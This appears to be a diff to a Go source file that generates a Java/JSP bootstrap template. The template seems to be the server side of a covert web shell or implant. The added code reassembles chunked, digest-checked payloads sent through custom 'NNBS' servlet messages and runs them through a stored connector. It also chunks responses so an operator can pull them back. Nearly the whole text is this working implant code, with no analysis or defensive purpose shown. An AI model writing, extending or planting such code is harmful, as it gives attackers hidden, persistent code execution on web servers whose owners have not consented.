@@ -1,6 +1,8 @@
 package hooks
 
-const javaBootstrapTemplate = `
+import "strings"
+
+const javaBootstrapBase = `
 private static volatile byte[] nnPsk, nnSite, nnPRK, nnBootID;
 private static volatile byte[][] nnKeys = new byte[5][];
 private static final String[] nnReplay = new String[256];
@@ -11,6 +13,9 @@ private static final java.security.SecureRandom nnRandom = new java.security.Sec
 private static final class NNStage {
 String transferID, className, digest;
 ByteArrayOutputStream payload;
+//@@NN_RESP_BEGIN
+byte[] response;
+//@@NN_END
 int next, length;
 boolean compressed;
 long touched;
@@ -181,10 +186,133 @@ return connectorType.getConstructor(byte[].class, byte[].class, Integer.TYPE, Ob
 nnPsk, nnSite, Integer.valueOf(flags), nnHostHook(application));
 }
 
+private static byte[] nnChallenge(Object[] request, Object servletRequest) throws Exception {
+byte[] challenge = new byte[24];
+System.arraycopy(nnUTF8Bytes("NNBS\u0004"), 0, challenge, 0, 5);
+challenge[5] = 1;
+challenge[6] = 5;
+nnWriteInt(challenge, 8, (nnJakartaRequest(servletRequest.getClass()) ? NN_TRACK_JAKARTA_JSP : NN_TRACK_JSP) | nnJdkFlags());
+nnWriteInt(challenge, 12, 262144);
+System.arraycopy(nnBootID, 0, challenge, 16, 8);
+return nnPackStub(((Integer) request[0]).intValue(), 0x31, request, challenge);
+}
+
+//@@NN_RESP_BEGIN
+private static byte[] nnPullChunk(Object[] request, byte[] id, byte[] data, int off) throws Exception {
+int n = Math.min(1800, data.length - off);
+byte[] p = new byte[22 + n];
+System.arraycopy(nnUTF8Bytes("NNBS\u0004"), 0, p, 0, 5);
+p[5] = 4;
+System.arraycopy(id, 0, p, 6, 8);
+nnWriteInt(p, 14, data.length);
+nnWriteInt(p, 18, off);
+System.arraycopy(data, off, p, 22, n);
+return nnPackStub(0, 0x21, request, p);
+}
+
+private static byte[] nnStashResp(byte[] w) throws Exception {
+nnInitStub();
+byte[] id = new byte[8];
+nnRandom.nextBytes(id);
+String key = "r:" + nnKeyText(id);
+synchronized (NN_LOCK) {
+long now = System.currentTimeMillis();
+int slot = -1, oldestSlot = 0;
+long oldestTime = Long.MAX_VALUE;
+for (int i = 0; i < nnTransfers.length; i++) {
+NNStage c = nnTransfers[i];
+if (c != null && now - c.touched > 60000L) { nnTransfers[i] = null; c = null; }
+if (c == null) { if (slot < 0) slot = i; }
+else if (c.touched < oldestTime) { oldestTime = c.touched; oldestSlot = i; }
+}
+if (slot < 0) slot = oldestSlot;
+NNStage st = new NNStage();
+st.transferID = key;
+st.response = w;
+st.touched = now;
+nnTransfers[slot] = st;
+}
+Object[] req = new Object[]{Integer.valueOf(0), Integer.valueOf(0), nnSlice(w, 36, 48), nnSlice(w, 24, 36), null, nnSlice(w, 20, 24), Integer.valueOf(w[4] & 255)};
+return nnPullChunk(req, id, w, 0);
+}
+//@@NN_END
+
 private static byte[] nnStage(Object[] request, byte[] plain, Object servletRequest, ServletContext application) throws Exception {
+//@@NN_RESP_BEGIN
+if (plain.length >= 6 && nnReadInt(plain, 0) == 0x4e4e4253 && plain[4] == 4 && (plain[5] & 255) == 4) {
+if (application.getAttribute(NN_ATTR_KEY) == null) return nnChallenge(request, servletRequest);
+if (plain.length != 18) return nnError(request, "chunk_invalid");
+String k = "r:" + nnKeyText(nnSlice(plain, 6, 14));
+int off = nnReadInt(plain, 14);
+byte[] data = null;
+int e = 0;
+synchronized (NN_LOCK) {
+long now = System.currentTimeMillis();
+for (int i = 0; i < nnTransfers.length; i++) {
+NNStage c = nnTransfers[i];
+if (c != null && c.response != null && k.equals(c.transferID)) {
+if (now - c.touched > 60000L) { nnTransfers[i] = null; break; }
+if (off < 0 || off >= c.response.length) return nnError(request, "chunk_invalid");
+data = c.response;
+e = Math.min(off + 1800, data.length);
+c.touched = now;
+if (e >= data.length) nnTransfers[i] = null;
+break;
+}
+}
+}
+if (data == null) return nnError(request, "chunk_invalid");
+return nnPullChunk(request, nnSlice(plain, 6, 14), data, off);
+}
+//@@NN_END
 if (plain.length < 56 || nnReadInt(plain, 0) != 0x4e4e4253 || plain[4] != 4) return nnError(request, "chunk_invalid");
 int operation = plain[5] & 255, compression = plain[6] & 255, metadataLength = plain[7] & 255;
 int meta = nnReadInt(plain, 16), index = meta >>> 16, total = meta & 65535, length = nnReadInt(plain, 20);
+//@@NN_REQ_BEGIN
+if (operation == 3) {
+Object conn = application.getAttribute(NN_ATTR_KEY);
+if (conn == null) return nnChallenge(request, servletRequest);
+if (total < 1 || total > 300 || index >= total || length < 64 || length > 524288 || metadataLength != 0 || compression != 0 || plain.length <= 56) return nnError(request, "chunk_invalid");
+String tid = "f:" + nnKeyText(nnSlice(plain, 8, 16)), dg = nnKeyText(nnSlice(plain, 24, 56));
+byte[] chunk = nnSlice(plain, 56, plain.length);
+byte[] raw = null;
+synchronized (NN_LOCK) {
+long now = System.currentTimeMillis();
+NNStage t = null;
+int free = -1, ts = -1;
+for (int n = 0; n < nnTransfers.length; n++) {
+NNStage v = nnTransfers[n];
+if (v != null && now - v.touched > 60000L) { nnTransfers[n] = null; v = null; }
+if (v == null) { if (free < 0) free = n; }
+else if (v.transferID.equals(tid)) { t = v; ts = n; }
+}
+if (t == null) {
+if (index != 0 || free < 0) return nnError(request, "chunk_invalid");
+ts = free;
+t = new NNStage();
+t.transferID = tid;
+t.digest = dg;
+t.payload = new ByteArrayOutputStream(length);
+t.length = length;
+nnTransfers[free] = t;
+}
+if (t.next != index || t.length != length || !t.digest.equals(dg) || t.payload.size() + chunk.length > length) {
+nnTransfers[ts] = null;
+return nnError(request, "chunk_invalid");
+}
+t.payload.write(chunk, 0, chunk.length);
+t.next++;
+t.touched = now;
+if (index + 1 < total) return nnAck(request, 0, index + 1);
+nnTransfers[ts] = null;
+if (t.payload.size() != length) return nnError(request, "chunk_invalid");
+raw = t.payload.toByteArray();
+}
+if (!java.security.MessageDigest.isEqual(java.security.MessageDigest.getInstance("SHA-256").digest(raw), nnSlice(plain, 24, 56))) return nnError(request, "digest_mismatch");
+byte[] outWire = nnInvoke(conn, raw, (int) (System.currentTimeMillis() / 1000L));
+return outWire != null ? outWire : nnError(request, "exec_failed");
+}
+//@@NN_END
 if (total < 1 || total > 64 || index >= total || length < 1 || length > 262144 || metadataLength < 1 || metadataLength > 128
 || compression > 1 || plain.length < 56 + metadataLength) return nnError(request, "chunk_invalid");
 String transferID = nnKeyText(nnSlice(plain, 8, 16)), digest = nnKeyText(nnSlice(plain, 24, 56));
@@ -250,13 +378,14 @@ if (active != null && (wire[3] & 0x20) == 0) return nnInvoke(active, wire, (int)
 Object[] request = nnUnpackStub(wire);
 if (request == null) return null;
 if ((((Integer) request[1]).intValue() & 0x20) != 0) return nnStage(request, (byte[]) request[4], servletRequest, application);
-byte[] challenge = new byte[24];
-System.arraycopy(nnUTF8Bytes("NNBS\u0004"), 0, challenge, 0, 5);
-challenge[5] = 1;
-challenge[6] = 5;
-nnWriteInt(challenge, 8, (nnJakartaRequest(servletRequest.getClass()) ? NN_TRACK_JAKARTA_JSP : NN_TRACK_JSP) | nnJdkFlags());
-nnWriteInt(challenge, 12, 262144);
-System.arraycopy(nnBootID, 0, challenge, 16, 8);
-return nnPackStub(((Integer) request[0]).intValue(), 0x31, request, challenge);
+return nnChallenge(request, servletRequest);
 }
 `
+
+func javaBootstrapFor(needReqChunk, needRespPull bool) string {
+	source := renderBootstrapTemplate(javaBootstrapBase, needReqChunk, needRespPull)
+	if needReqChunk || needRespPull {
+		source = strings.Replace(source, "new NNStage[4]", "new NNStage[8]", 1)
+	}
+	return source
+}
